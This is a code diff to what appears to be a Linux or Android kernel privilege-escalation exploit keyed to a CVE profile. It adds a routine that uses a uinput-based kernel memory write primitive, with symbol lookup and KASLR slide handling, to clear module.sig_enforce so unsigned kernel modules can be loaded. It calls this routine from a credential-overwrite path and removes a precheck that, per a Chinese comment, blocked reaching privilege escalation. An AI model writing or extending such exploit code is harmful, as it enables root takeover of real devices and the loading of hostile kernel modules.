@@ -134,12 +134,12 @@
 #include "ksu_boot.h"
 #include "parked.h"
 #include "profile.h"
+#include "../common/ksyms_lookup.h"
 
 static struct cve99491_profile g_prof;
 static struct ksu_features g_ksu_feat = { .su_compat = 1, .shell_adb_only = 0 };
 
-extern int ko_syms_check(const char *path, const char *release, int *count_out,
-                         char *err, size_t errlen);
+/* ko_syms_check declaration removed in 9.732: symbol repair lives in ek-loader. */
 
 #define WACOM_VID 0x056a
 #define PHYS_COMMON "uhidpair/99"
@@ -2425,6 +2425,84 @@ static int uchain_re(struct pchain *pc, unsigned long long target,
 out:
     free(pl);
     return rc;
+}
+
+/* read_static is defined below; the self-clear only uses its uinput branch. */
+static int read_static(struct pchain *pc, unsigned long long tgt,
+                       unsigned char *prev, unsigned char *out, size_t n,
+                       long spray_n);
+
+/* Clear module.sig_enforce in this engine's uid-0/permissive ksu window,
+ * using only this engine's uinput chain writer.  The symbol comes from the
+ * full table (EXTRACTKIT_SYMS / CVE99491_SYMS) or /proc/kallsyms; no chain
+ * profile is involved.  Neighbouring bytes are not ours to zero: the bool is
+ * the low byte of a 32-bit word (some 6.12 tables place a lockdep key at +1).
+ * Read that word with the same uinput primitive, keep its upper 24 bits, and
+ * store the result through EV_ABS.  Readback of the parameter is mandatory. */
+static int self_clear_sig_enforce(struct pchain *pc, unsigned long long slide,
+                                  long spray_n)
+{
+    unsigned long long target = 0;
+    int state = -1;
+    int r = ek_runtime_target("sig_enforce", slide, &target);
+
+    if (r != 1) {
+        printf("[*] sigclear: no sig_enforce symbol (lookup=%d)\n", r);
+        printf("SIGCLEAR=skipped_no_symbol\n");
+        return 0;
+    }
+    if (ek_sig_enforce_state(&state) != 0) {
+        printf("SIGCLEAR=skipped_absent target=%#llx\n", target);
+        return 0;
+    }
+    if (state == 0) {
+        printf("SIGCLEAR=already_zero target=%#llx\n", target);
+        return 0;
+    }
+    if (ek_sig_enforce_sysfs_try() == 0) {
+        printf("SIGCLEAR=off_sysfs target=%#llx readback=0\n", target);
+        return 0;
+    }
+    if ((target & 3ULL) || !g_uchain) {
+        printf("SIGCLEAR=failed target=%#llx aligned=%d uchain=%d\n",
+               target, !(target & 3ULL), g_uchain);
+        return -1;
+    }
+    printf("[*] sigclear: self primitive target=%#llx slide=%#llx\n",
+           target, slide);
+    {
+        unsigned char prev[4] = {0, 0, 0, 0};
+        unsigned char orig[4] = {0, 0, 0, 0};
+        if (read_static(pc, target, prev, orig, sizeof(orig), spray_n) != 0
+            || !g_uchain) {
+            printf("SIGCLEAR=failed target=%#llx readback=read_primitive\n",
+                   target);
+            return -1;
+        }
+        unsigned int word = (unsigned int)orig[0]
+                          | ((unsigned int)orig[1] << 8)
+                          | ((unsigned int)orig[2] << 16)
+                          | ((unsigned int)orig[3] << 24);
+        if ((word & 0xffU) == 0) {
+            printf("SIGCLEAR=failed target=%#llx readback=unexpected_zero\n",
+                   target);
+            return -1;
+        }
+        unsigned int kept = word & 0xffffff00U;
+        printf("[*] sigclear: word=%#x keep=%#x\n", word, kept);
+        if (uchain_re(pc, target, EV_ABS, 0, (int)kept) != 0) {
+            printf("SIGCLEAR=failed target=%#llx primitive=uchain\n", target);
+            return -1;
+        }
+    }
+    usleep(2000);
+    state = -1;
+    if (ek_sig_enforce_state(&state) == 0 && state == 0) {
+        printf("SIGCLEAR=off_primitive target=%#llx readback=0\n", target);
+        return 0;
+    }
+    printf("SIGCLEAR=failed target=%#llx readback=%d\n", target, state);
+    return -1;
 }
 
 /* no-tracefs: a post-bootstrap miss is retried briefly and then parks;
@@ -4894,6 +4972,12 @@ static int run_real_cred(struct anchor *a, unsigned long long base,
                 oracle_shutdown();
                 return 1;
             }
+            if (self_clear_sig_enforce(&pa, slide, o->spray_n) != 0) {
+                printf("[-] ksu: sig_enforce clear failed\n");
+                fflush(stdout);
+                oracle_shutdown();
+                return 1;
+            }
             /* No pad trigger remains: disarm the system-wide kmem probe
              * before the loader runs. */
             oracle_shutdown();
@@ -5943,20 +6027,8 @@ int main(int argc, char **argv) {
         fprintf(stderr, "[!] mode=no-tracefs is non-mainline (maintained); "
                 "its KSU path measured a 5/5 clean-boot block\n");
 
-    if (ksu) {
-        int syms_count = 0;
-        char syms_err[64] = "";
-
-        if (ko_syms_check(syms_path, g_prof.release, &syms_count,
-                          syms_err, sizeof syms_err) != 0) {
-            printf("[!] ko-syms precheck failed: %s (table %s)\n",
-                   syms_err, syms_path);
-            return 2;
-        }
-        printf("[*] ko-syms precheck: %d symbols for %s\n", syms_count,
-               g_prof.release);
-    }
-
+    /* 装载与 ko 符号修补已移交统一 finalizer（ek-loader）；这里不再做链内
+     * 预检，否则任何内核都会在启动即退，根本进不到提权。 */
     printf("[*] profile=%s release=%s workdir=%s label=\"%s\" verified=%u\n",
            profile_path, g_prof.release, g_prof.ksu_workdir, g_prof.label,
            g_prof.verified);
